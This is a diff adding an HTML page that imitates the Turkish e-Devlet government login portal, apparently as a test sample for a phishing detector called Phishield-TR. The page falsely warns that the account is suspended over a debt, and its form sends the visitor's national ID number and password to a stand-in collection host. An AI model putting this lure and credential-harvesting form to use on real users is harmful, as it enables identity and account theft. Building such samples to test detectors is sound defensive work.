@@ -1,0 +1,28 @@
+<!doctype html>
+<html lang="tr">
+<head>
+<meta charset="utf-8">
+<title>e-Devlet Kapısı - Giriş Doğrulama</title>
+<style>
+  body{font-family:Segoe UI,Arial,sans-serif;background:#f3f5f8;margin:0}
+  header{background:#c8102e;color:#fff;padding:18px 32px;font-size:22px}
+  main{max-width:420px;margin:40px auto;background:#fff;padding:28px;border-radius:8px;box-shadow:0 2px 10px #0002}
+  input,button{width:100%;padding:10px;margin:8px 0;box-sizing:border-box}
+  button{background:#c8102e;color:#fff;border:0;border-radius:4px;font-size:15px}
+  .warn{color:#a00;font-size:13px}
+</style>
+</head>
+<body>
+<!-- DEMO ONLY: a harmless imitation for testing Phishield-TR. The form posts to a non-resolvable host. -->
+<header>e-Devlet Kapısı</header>
+<main>
+  <h2>Hesabınız askıya alındı</h2>
+  <p class="warn">Borcunuz bulunmaktadır. Hesabınızı doğrulamak için giriş yapın.</p>
+  <form action="https://veri-topla.example.invalid/kaydet.php" method="post">
+    <input name="tckn" placeholder="T.C. Kimlik No">
+    <input name="pw" type="password" placeholder="e-Devlet Şifresi">
+    <button>Doğrula</button>
+  </form>
+</main>
+</body>
+</html>
